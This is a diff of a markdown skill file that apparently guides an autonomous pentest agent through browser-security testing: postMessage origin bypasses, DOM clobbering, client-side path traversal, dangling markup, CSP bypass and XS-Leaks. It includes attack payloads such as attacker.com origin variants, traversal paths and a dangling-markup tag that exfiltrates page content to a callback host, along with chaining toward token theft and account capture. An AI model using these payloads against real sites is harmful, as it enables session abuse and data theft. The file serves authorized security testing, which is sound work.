@@ -1,219 +1,123 @@
 ---
 name: browser-security
-description: Browser-internals security testing for browsing-context relationships, postMessage, client-side path traversal, XS-Leaks, service workers, Web Workers, navigation behavior, CSP interactions, caches, and cross-origin state machines
+description: Browser trust boundaries - postMessage/iframe origins, DOM clobbering, client-side path traversal, dangling markup, CSP reality, XS-Leaks
 class: browser_security
 class_registry: false
 tier: methodology
 display_name: Browser Security & DOM Testing (agent-browser Operation)
 ---
-# Browser Security
+# Browser Security & DOM Testing
 
-Use this skill when exploitability depends on browser behavior beyond a basic HTML injection. Model origins, browsing contexts, navigation history, workers, caches, router decoding, request metadata, and user activation as explicit state.
+Use this skill when exploitability depends on browser behavior beyond a basic HTML injection: origins, browsing contexts, window/frame ownership, router decoding, CSP, caches, and user activation. Pair with `xss`, `oauth`, `open_redirect`, `csrf`, or `semantic_confusion` when one of those is the primary class; load `electron_desktop_apps` for Electron renderers with preload/IPC bridges. For an agent test: controlled browser profile in the sandbox, synthetic accounts, target allowlist, redact tokens and message contents from captures, restore monkey-patched APIs and unregister test workers after validation. Never attempt to spoof browser-generated `event.origin` — vary the sender URL instead and record the serialized origin the browser supplies.
 
-Pair this skill with `xss`, `oauth`, `open_redirect`, `csrf`, or `semantic_confusion` when one of those is the primary vulnerability class. For an Electron renderer with a preload or IPC bridge, load `electron_desktop_apps` to analyze whether navigation and origin transitions reach native capability.
+## When this applies
 
-## Safety Boundary
+- A response contains `addEventListener("message", ...)` listeners, or the page runs inside/next to an iframe, popup, or opener relationship you can influence (`window.open` targets, named frames).
+- HTML injection is possible but `<script>` is blocked (CSP nonce/hash, sanitizer) — markup-only injection still pays through DOM clobbering and dangling markup.
+- A frontend framework routes (`useParams`, `useSearchParams`, `location.hash`, `location.pathname`) interpolate into `fetch()`/XHR URLs.
+- CSP, COOP/COEP/CORP, or `X-Frame-Options` are present — their per-route differences are attack surface, not just a defense.
+- Service workers, Cache API, or IndexedDB are in play, or constrained script executes in a worker/Blob context.
+- Exploitability hinges on browser state: window names, history, activation, navigation type — not server logic alone.
 
-- Use a controlled browser profile, synthetic account/data, explicit target allowlist, and a fresh assessment-specific proxy/CA when interception is required.
-- Redact tokens, cookies, message contents, storage values, and personal data from console logs, captures, recordings, and reports.
-- Treat oversized URLs/headers, cookie inflation, redirect loops, cache exhaustion, and high-rate timing trials as resource/denial-of-service tests; run them only with strict ceilings in a restartable lab.
-- Do not attempt to set or spoof browser-generated `event.origin`. Vary the sender URL and record the serialized origin supplied by the browser.
-- Restore monkey-patched browser APIs and unregister test workers/caches after validation.
+## Mature-program reality
 
-## Browser State Model
+Fixed on hardened targets: postMessage handlers with no origin check on obvious endpoints, classic `innerHTML` DOM XSS, `javascript:` URL navigation, naive `window.open` sinks.
 
-For each relevant page or worker, record:
+Still breaking 2024-2026:
 
-- origin and site, including transitions after navigation
-- top-level window, opener, parent, child frames, named contexts, and retained references
-- sandbox flags, CSP `frame-ancestors`, COOP, COEP, CORP, and X-Frame-Options
-- service-worker controller and scope
-- storage access: cookies, local/session storage, IndexedDB, Cache API
-- navigation/history entries and redirect type: HTTP, JavaScript, form, meta refresh
-- user-activation and interaction requirements
-- browser family/version and enabled experimental features
+- **Origin checks written as string operations** (`startsWith`, `indexOf`, regex over the serialized origin) instead of URL-parse-then-compare. Bypassed with sibling domains (`trusted.example.attacker.com`), userinfo (`https://trusted.example@attacker.com`), and redirect-chained senders. Most apps never fixed the parsing, only added the check.
+- **Sender trust tied to contestable identifiers**: `event.source === someWindow` or opener references where the attacker can win the window-name race, reuse a named frame, or inherit the reference through a blocked intermediate frame.
+- **DOM clobbering surviving sanitizers**: markup-only injection overriding `window.config`, form-control `name` collisions, anchor `id`/`name` pairs the app later reads as URLs or objects.
+- **Client-side path traversal (CSPT)**: framework-decoded router params concatenated into authenticated fetch paths. The browser's own origin attaches cookies and CSRF tokens automatically, so CSPT converts into authenticated state change from the trusted origin (CSPT2CSRF) with zero cross-site content — usually the highest-value escalation on mature programs.
+- **Dangling markup** where CSP blocks script but allows attacker-controlled markup: unclosed attribute/img exfiltrating adjacent page HTML (tokens in forms, meta tags) to a callback host.
+- **Real but brittle CSP**: nonce disclosed in scriptless-reflected positions, `strict-dynamic` with allowlisted gadget hosts (CDN JS with eval-adjacent gadgets), missing `base-uri`, per-route policy drift on error/API/static/callback paths.
+- **XS-Leaks that survived**: frame-count, load/error-event, and timing oracles against endpoints that did not adopt COOP/CORP uniformly.
+- Chrome Local Network Access is permission-gated and split (`local-network` vs loopback); a working server-side SSRF does not establish browser-to-LAN reachability. Verify permission state before claiming it; treat as a niche branch, not a default.
 
-Draw the context graph. Security checks on `event.origin`, `event.source`, or a popup reference are meaningful only when the lifetime and ownership of that context are understood.
+## Fingerprint first
 
-## High-Value Surfaces
+Two harmless observations decide the branch:
 
-### postMessage and Window Relationships
+1. **Header/policy map**: capture the exact target page (not a sibling route) with `view_request` / `list_requests`. Record CSP directives, framing headers, cookie SameSite, and whether the route is client-rendered. Nonce-based CSP → gadget/nonce-leak branch; `unsafe-inline`/wildcards → direct injection branch; weaker policy on error/API/static/callback routes → drift branch (often the only hole).
+2. **Pre-navigation runtime instrumentation**: post-load hooks miss boot-time listeners. Run CDP instrumentation *before* app JS (`metis-dom-tracer "https://target/app?id=<canary>" --canary <canary>` in the sandbox, or an init script that hooks `window.addEventListener`/`fetch` and restores after): enumerate `message` listeners via `DOMDebugger.getEventListeners(window)`, probe `MessageEvent.prototype.data` with a recursive ES6 Proxy to reveal which properties minified handlers read, and log CSPT fetch/XHR path interpolations. A handler that reads `data.action` before any origin decision, or compares origin with a regex, is the primary target. No listeners and no router-param fetch sinks → drop to the XS-Leak/cache branches.
 
-- Enumerate listeners and senders; record message schema, origin check, source check, and reachable sinks/actions.
-- Validate origins after URL parsing and canonicalization, not with raw-string regexes.
-- Test numeric/alternate IP forms, userinfo, path masquerading as a host suffix, and redirects.
-- Treat predictable `window.open()` target names and iframe names as potentially shared namespace entries. Confirm reuse within the same browsing-context group, opener chain, COOP state, and relevant navigation/message timing.
-- Check whether a blocked intermediate frame leaves a useful browsing-context relationship intact.
-- Use random per-flow names or `_blank` with `noopener` where an opener relationship is unnecessary.
+Also grep harvested sources: `harvest_source_maps` output lands under `/workspace/.metis/sourcemaps/<host>/`; search with `rg` for `postMessage`, `window.open`, named targets, `useParams`/`useSearchParams` flowing into `fetch`, `dangerouslySetInnerHTML`/`v-html`/`bypassSecurityTrust*`, service-worker registration, Cache API writes, Blob URLs, dynamic `import()`, and `document.currentScript` gadget loaders. Cross-check CSP across document/API/error/redirect routes with `extract_endpoints_from_js` for route definitions.
 
-### Client-Side Path Traversal
+## Test ladder
 
-Trace the complete source-to-request pipeline:
+Ordered cheapest-first. Every probe is benign unless marked.
 
-```text
-browser URL -> router parser -> route/query/hash accessor -> app interpolation -> fetch/XHR -> final normalized URL
-```
+### Rung 1 — postMessage origin-check quality
 
-- Test path parameters, query parameters, and hashes independently.
-- Determine exactly where `%2F`, `%5C`, `%2E`, and double-encoded forms decode or re-encode.
-- Instrument `fetch`, XHR, Axios, router navigation, and server-side fetch wrappers to capture the final URL.
-- Escalate only after identifying the sink: state-changing API for CSRF-like impact, HTML/attachment response rendered in an unsafe sink for XSS, or server-side fetch for SSRF.
-- Do not assume the same framework API behaves identically in client components, server components, and route handlers.
+**Probe**: from a controlled origin, post a schema-shaped message (`win.postMessage(JSON.stringify({action:"x", ...}), "*")`, then with the exact trusted origin string). **Oracle**: the listener reacts — navigation, DOM update, credentialed fetch, state change. **Proves**: handler reachable cross-origin; map its reachable action set next.
 
-### XS-Leaks and Cross-Origin Oracles
+Then attack the check itself, cheapest variants first: subdomain suffix (`trusted.example.attacker.com`), userinfo (`https://trusted.example@attacker.com`), fragment/path masquerade, and a trusted-origin URL that 302s to you. **Oracle**: any variant accepted. **Proves**: string-based origin comparison — file with that exact variant.
 
-Inventory observable signals that do not require reading the cross-origin response:
+### Rung 2 — sender trust (source checks)
 
-- load/error events for script, image, stylesheet, frame, media, and module elements
-- timing, connection reuse, cache state, redirect count, and navigation success
-- window/frame count, focus, history length, and resource dimensions
-- browser-generated error pages and status-dependent behavior
-- request headers such as `Sec-Fetch-Dest`, `Sec-Fetch-Mode`, and `Origin`
+**Probe**: when the handler checks `event.source === trustedWindow` or an opener reference, open the target from your page with a matching `window` name, or embed it as an iframe named after a predictable app frame. **Oracle**: message accepted from your context. **Proves**: trust bound to a name/reference you can contest, not to an origin. Random per-flow names, `noopener`, or COOP isolation kill this branch.
 
-Test controls such as ORB, CORP, COEP, and MIME enforcement. A service worker or alternate fetch path can change request destination metadata and therefore change whether a blocked response becomes a network error or an empty response. Validate the oracle across authenticated and unauthenticated control cases.
+### Rung 3 — DOM clobbering
 
-### Service Workers and Caches
+**Probe**: inject markup-only payloads where sanitizer/CSP allows elements: `<a id=config>`, `<a id=config name=url href=...>`, `<form><input name=action value=...>`, nested `<img name=...>` pairs for object paths (`<a id=x><a id=x name=y>` → `window.x.y`), plus `id`/`name` colliding with app globals the page reads (`window.config`, `window.renderer`). **Oracle**: load the page without injection and show the global is undefined/different; with injection, show the app consumed your value (URL fetched, branch taken). **Proves**: HTML-only injection reaches a JS-decided sink. Only a finding when the clobbered value flows to `src`/`href`/navigation/`Function`-adjacent code.
 
-- Map service-worker registration scope, update lifecycle, controller acquisition, and fetch handlers.
-- Inspect Cache API keys and responses; determine whether HTML or JavaScript is served directly from a writable cache.
-- Test whether a constrained script context can poison app-managed cache entries later consumed by a normal page or service worker.
-- Treat service-worker persistence as high impact, but prove registration/control scope and update survivability.
-- Compare a direct subresource request with the same request proxied through `fetch(event.request)`; request destination and mode can differ.
+### Rung 4 — client-side path traversal (CSPT)
 
-### Web Workers and Constrained Script Execution
+**Probe**: in the sandbox browser, capture the **final wire URL** (not the input string) for router params fed into fetch: `/profile/%2f%2e%2e%2fadmin`, `/profile/..%2fadmin`, `#/settings/../../x`, query variants. **Oracle**: the request on the proxy differs from the app-visible route, or the API returns a different resource; a paired sibling path without the traversal shows the decode is param-controlled. **Proves**: CSPT source→sink. Record with `record_primitive(primitive_type="cspt_sink", value="fetch('/api/user/'+id)", source_surface=<route>, description=...)`, then run `synthesize_attack_chains()` for the CSPT→CSRF direction: the request originates from the app's own origin, so CSRF tokens and SameSite cookies ride along — it defeats token defenses and SameSite in one move.
 
-When script runs inside a worker, inventory capabilities instead of dismissing it as low impact:
+### Rung 5 — dangling markup
 
-- credentialed same-origin `fetch` for data access and state changes
-- `postMessage` gadgets into the main page
-- IndexedDB and Cache API shared with other same-origin contexts
-- Blob construction and object URLs
-- import mechanisms, WebSocket, and available browser-specific APIs
+**Probe**: when script is blocked but raw markup lands, inject an unclosed tag spanning the next chunk of victim HTML: `<img src="//callback-host/x?leak=`. Configure with `configure_callback_endpoint` and a unique per-test label; run `check_callback_hits` afterwards. **Oracle**: a hit whose path contains page content up to the next quote (form tokens, meta tags, emails rendered after the injection point). **Proves**: scriptless cross-origin exfiltration. Dead on pages where nothing sensitive renders after injection, or if a CSP `img-src` blocks the callback host.
 
-Prove the strongest reliable capability first. If escalation requires a user gesture, document the exact gesture, timing, browser, and visibility rather than calling it zero-click XSS.
+### Rung 6 — CSP reality check
 
-### Navigation and Redirect Control
+**Probe**: collect CSP on every response class. Test the ranked bypasses: (a) is the nonce reflected in any attacker-influenced position (search the response for the nonce in content you control — a scriptless reflection still leaks it)? (b) allowlisted gadget hosts (`*.google.com`, cdnjs, `*.cloudfront.net` JSONP/eval gadgets)? (c) missing `base-uri` with injectable `<base>`? (d) `strict-dynamic` with a controllable `document.currentScript` loader? (e) `frame-ancestors`/policy drift on error routes? **Oracle**: a reflected nonce **plus** one controllable script sink, or a gadget host reachable through an existing injection. **Proves**: CSP bypass only when the second sink exists — a nonce leak or missing `base-uri` alone is not a finding.
 
-- Distinguish HTTP 30x, script navigation, form submission, meta refresh, and popup navigation.
-- Test invalid or blocked URL schemes and WAF-generated error pages only when they support a real flow. Oversized URLs/headers, cookie-path-specific header inflation, redirect limits, and navigation throttling are restartable-lab-only tests with strict size/iteration limits and health checks.
-- A sandbox inherited by a new top-level context can selectively block forms, scripts, popups, or navigation; enumerate the exact flag set.
-- Preserve and inspect history when a built-in error page replaces the active document; do not assume the errored URL is lost.
+### Rung 7 — XS-Leak oracles (only when rungs 1-6 are dry)
 
-### CSP and Browser Parsing
+**Probe**: frame a status-differentiating endpoint and count `window.frames.length`, or compare load/error events and response timing across two resource states (exists vs missing, authorized vs not) in ≥20 paired randomized trials; use `verify_timing_differential` for the timing class. **Oracle**: statistically separated outcomes with a noise baseline, stable across networks. **Proves**: cross-origin state inference about a resource the attacker cannot read. COOP+CORP+cache partitioning deployed everywhere kills this branch — verify before writing anything.
 
-- Evaluate the delivered policy on the exact response, including redirects and error/API/static paths.
-- Map nonces, hashes, `strict-dynamic`, allowed schemes, trusted script gadgets, `base-uri`, `frame-ancestors`, and Trusted Types.
-- Test parser namespaces and repairs in HTML, SVG, and MathML. A protected attribute or sanitizer rule in the HTML namespace may behave differently after namespace transitions.
-- Treat scriptless disclosure of a nonce or trusted URL as a primitive; prove a second controllable sink before claiming bypass.
-- For response splitting, consider whether a same-origin endpoint can be turned into a script resource with a controlled body length or framing.
+### Rung 8 — workers and caches
 
-### Local Network and Loopback Access
+**Probe**: when constrained script executes (worker, Blob URL), inventory capabilities instead of dismissing impact: credentialed same-origin `fetch`, `postMessage` gadgets into the main page, shared Cache API/IndexedDB writes. **Oracle**: a later main-thread context or session consumes the value you wrote. **Proves**: persistence/exfil. Service-worker scope hijack is high impact but requires proving registration scope, controller acquisition, and update survivability; compare a direct subresource request with the same request proxied through the SW fetch handler (destination/mode can differ).
 
-Identify the browser build, enabled flags, permission state, and enterprise policy; consult its current Local Network Access documentation and verify actual behavior with controlled requests. Test DNS rebinding and browser-to-local-service chains in both permission-denied and permission-granted states. A successful server-side request does not establish browser reachability ([Chrome LNA](https://developer.chrome.com/blog/local-network-access)).
+**Stop rules**: listener parses origin as a URL, matches exact origin + schema + source → postMessage branch dead. Router param never reaches a URL sink on the wire → CSPT dead. CSP intact on every response class, no gadget host, no nonce reflection → CSP branch dead; do not brute-force bypass lists.
 
-Discover which permission names and aliases the target supports, including `local-network`, `loopback-network`, and `local-network-access`. Record which destination class was permitted before claiming access to both LAN and localhost services ([permission reference](https://developer.chrome.com/release-notes/145#local_network_access_split_permissions)).
+## Verification discipline
 
-### JavaScript Gadget Discovery
+- Every postMessage claim needs paired controls: identical message from the trusted origin (must succeed) and from your origin (observed behavior), plus the origin-string variant that was rejected — proving the check exists but is bypassable. Use `verify_boolean_differential` on handler side effects (state change present/absent), not console output.
+- Clobbering: two loads — without injection the global is undefined/different, with injection the app consumes your value. A name collision nothing reads is a dead end.
+- CSPT: capture the browser-parsed final request via the proxy; pair with a benign sibling path that does not traverse. State-changing impact is proven by reading the changed state back, not by the fetch firing.
+- Dangling markup / XS-Leaks: `configure_callback_endpoint` + unique canary labels (`verify_canary_or_math` for timing separation); a callback hit carrying only your own label is a false positive. Quantify leak separation with a noise baseline; a single hit is not an oracle.
+- Record the interaction requirement precisely: click, drag, popup permission, login state, timing window. Never claim zero-click when a gesture is needed.
+- Cross-browser scope: name Chromium/Firefox/Safari applicability for browser-specific primitives and retest; these behaviors change faster than server-side ones.
 
-- When direct calls are blocked, inspect implicit coercions (`toString`, `valueOf`, iterators, getters, proxies) and callbacks invoked by accessible library functions.
-- Search for functions whose `this` object and arguments can be attacker-shaped.
-- Build a bounded harness to enumerate reachable globals and observe property reads/calls; avoid assuming one library gadget is universal.
-- Validate the complete call chain to a dangerous sink such as navigation, HTML insertion, `eval`, `Function`, or a privileged API.
+## Evidence to file
 
-## Reconnaissance
+- Browsing-context graph at exploit time: origins, opener/parent/child relations, names, COOP/COEP/CORP/CSP of each context, browser family/version.
+- postMessage: browser-supplied serialized `event.origin` and `event.source` (attacker-supplied strings are not evidence), full `event.data`, resulting privileged action, and the rejected-control variant.
+- CSPT: source route URL → final wire request URL (proxy capture ID) → security-relevant response or state change.
+- Clobbering: DOM snapshot with injected nodes + the app's subsequent consumption.
+- Dangling markup: injection response + callback hit log with leaked content prefix.
+- XS-Leaks: trial table (n, outcomes per state) + timing distribution.
+- The validator re-runs the probe pair (benign control + exploit variant) in a fresh browser profile.
 
-### Pre-Navigation Runtime Instrumentation (`metis-dom-tracer`)
+## Dead ends
 
-Post-load `agent-browser eval` hooks miss listeners and fetches executed during page boot and framework hydration. Always run pre-navigation CDP instrumentation first inside the sandbox:
+- `alert()`-only DOM XSS; postMessage that reaches a listener but fails schema/state validation before any privileged action.
+- Spoofing `event.origin` — the browser generates it; vary the sender URL instead.
+- XS-Leaks against apps with COOP+CORP+cache partitioning uniformly deployed; pre-2023 catalogs (history-length variants, cache timing on partitioned caches).
+- Named-window hijack where names are randomized per flow, `noopener` is set, or COOP isolates the group.
+- "Worker executes" with no sensitive API, shared state, or main-thread gadget reachable.
+- CSP nonce disclosure with no controllable sink to reuse it; brute-forcing bypass lists against modern `strict-dynamic`+nonce deployments without a gadget host.
+- Browser LNA claims without verifying permission/flag state; oversized-URL/header/cookie inflation and redirect-loop tests without a restartable lab and strict ceilings.
 
-```bash
-metis-dom-tracer "https://target.com/app?id=metis7x" --canary metis7x --header "Cookie: session=..."
-```
+## Chain opportunities
 
-`metis-dom-tracer` injects hooks via CDP `Page.addScriptToEvaluateOnNewDocument` *before* any application JavaScript runs, queries `DOMDebugger.getEventListeners(window)` for all attached `message` listeners, probes `MessageEvent.prototype.data` with a recursive ES6 `Proxy` to reveal accessed property trees inside minified handlers, logs CSPT `fetch`/`XHR` path interpolations, captures `securitypolicyviolation` events, and evaluates `Content-Security-Policy` headers for `missing_base_uri`, `strict_dynamic_gadget_surface`, and `importmap` vectors.
-
-If supplementary live interactive inspection in a controlled `agent-browser` profile is needed after load, wrap `window.fetch` or restore it afterward without logging credentials.
-
-Also inspect DevTools network initiators, service workers, storage, CSP violations, frame tree, and navigation history. Use raw browser behavior for validation; command-line HTTP clients cannot reproduce origin/window/worker semantics.
-
-### Source Review
-
-- Inspect unpacked source maps automatically saved to `/workspace/.metis/sourcemaps/<host>/` by `harvest_source_maps` / `discover_api_surface` using `rg` or `ast-grep` (`sg`).
-- Search for `postMessage`, message listeners, `BroadcastChannel`, `window.open`, named targets, opener/parent access, frame creation, and sandbox attributes.
-- Search for router parameter APIs (`useSearchParams`, `useParams`, `location.pathname`) flowing into `fetch`, Axios, navigation, or HTML rendering.
-- Search for service-worker registration, Cache API writes, worker constructors, Blob URLs, dynamic `import()`, and bundler chunk loaders (`document.currentScript`).
-- Search for raw HTML sinks (`dangerouslySetInnerHTML`, `v-html`, `bypassSecurityTrust*`, rich-text editor ASTs) in every supported frontend framework.
-- Compare CSP and framing headers across document, API, static, callback, redirect, and error routes.
-
-## Autonomous Metis Tool Orchestration for Browser Security
-
-Browser internals and client-side flaws require rigorous script analysis and headless DOM instrumentation:
-
-### 1. Bundle Analysis via `extract_endpoints_from_js`
-- Pass all captured client bundles to `extract_endpoints_from_js(js_content=bundle_text)`:
-  - Identifies client-side routing definitions (`react-router`, `vue-router`, Next.js app router).
-  - Extracts parameters interpolated into dynamic `fetch()` calls.
-  - Flags potential CSPT (Client-Side Path Traversal) source-to-sink patterns.
-
-### 2. CSPT Primitive Recording & Attack Chain Synthesis
-- When a client-side path traversal is identified (e.g. `fetch('/api/user/' + id)` where `id` allows `../../`):
-  - Record the primitive:
-    ```json
-    record_primitive(
-      primitive_type="cspt_sink",
-      value="fetch('/api/user/' + id)",
-      source_surface="https://target.com/profile",
-      description="Client-side path traversal in hash/query parameter routed into authenticated fetch()"
-    )
-    ```
-- Invoke `synthesize_attack_chains()`:
-  - Chains CSPT with CSRF: Bypasses SameSite cookie protections by triggering state-changing requests from the browser's own trusted origin.
-  - Chains CSPT with XSS: Points the dynamic fetch to an attacker-controlled profile endpoint that returns malicious JSON rendered in `innerHTML`.
-
-### 3. Headless Browser Validation in `agent-browser`
-- Instrument execution in `agent-browser` and verify observable DOM effects (`window.__metis_verified = true`, `document.title === 'METIS_XSS_VERIFIED'`).
-
-## Testing Methodology
-
-1. **Define the browser state** - Origin/site, context graph, policies, workers, storage, and activation.
-2. **Identify a source and observable sink** - Message, URL component, cache entry, navigation, load/error event, or implicit call.
-3. **Trace transformations** - URL parsing, framework decode, browser normalization, request destination, and document replacement.
-4. **Build paired controls** - Same-origin/cross-origin, status success/error, worker/direct, unique/predictable window name, encoded/raw path.
-5. **Prove the primitive** - Data transfer, path change, state oracle, cache modification, or context capture.
-6. **Escalate deliberately** - Chain to a privileged action, sensitive disclosure, SSRF, or executable DOM sink.
-7. **Cross-browser check** - At minimum record Chromium/Firefox/Safari applicability when the primitive is browser-specific.
-8. **State interaction requirements** - Click, drag, popup permission, timing window, login state, and visual deception.
-
-## Validation
-
-1. Capture the context graph and relevant policies at exploit time.
-2. Show the exact browser-parsed origin or final request URL, not just the attacker-supplied string.
-3. For postMessage, prove both message origin and source/context ownership.
-4. For XS-Leaks, repeat randomized success/failure trials and quantify separation and noise.
-5. For workers/caches, show which later context consumes the modified data.
-6. For client-side traversal, capture the final network request and the security-relevant response/action.
-7. For interaction-dependent chains, provide a screen recording or deterministic event trace.
-
-## False Positives
-
-- A message reaches a listener but fails schema, origin, source, or state validation before any action
-- A router decodes traversal characters but the value never reaches a URL/path sink
-- Different load/error behavior caused by unstable network rather than protected state
-- Worker script execution with no sensitive API, shared state, main-thread gadget, or meaningful action
-- CSP nonce disclosure without a controllable way to reuse it in an executable sink
-- Named-window collision blocked by origin scoping, randomized names, COOP, or `noopener`
-- Browser-specific behavior reported without the required version, flag, or user interaction
-
-## Pro Tips
-
-1. Treat browsing-context names as attacker-contestable identifiers unless randomized.
-2. Query parameters are usually decoded automatically; path parameters vary by router and execution context.
-3. Compare request metadata, not just URLs. Service workers can alter destination/mode semantics.
-4. A strict origin check does not compensate for attacker control of the supposedly trusted window reference.
-5. Error pages, redirects, and blocked frames still mutate history and context relationships.
-6. Keep browser-version claims narrow and retest; these behaviors change faster than server-side primitives.
-7. Prefer a small state-machine explanation over a large payload catalog.
-
-## Summary
-
-Browser exploitation is state-machine exploitation. Map origins, context references, policies, workers, storage, navigation, and decoding as one system. Prove each state transition with browser evidence, then chain only the primitives that survive the target's browser and interaction constraints.
+- `cspt_sink` → CSPT2CSRF: authenticated state change (email/role change) from the app's own origin — pair with the `csrf` skill and `synthesize_attack_chains()`.
+- `postmessage_handler` (weak origin/source check) → XSS if a reachable action renders attacker data; forced actions or same-origin SSRF if it drives fetch/navigation.
+- `dom_clobbering` → DOM XSS when the clobbered value flows to a script/URL sink; config injection for behavior hijack.
+- `dangling_markup_callback` → token/secret exfiltration; chain with forced flows for full account capture.
+- `csp_nonce_leak` + one reflected script sink → full XSS on a nonce-protected page.
+- `cache_poisoning` (worker/Cache API write) → stored XSS or credential capture for later sessions.
+- XS-Leak oracle → resource-existence inference → enumeration primitive chained into `shadow_api` / IDOR surfaces via `synthesize_attack_chains()` and `execute_attack_chain`.
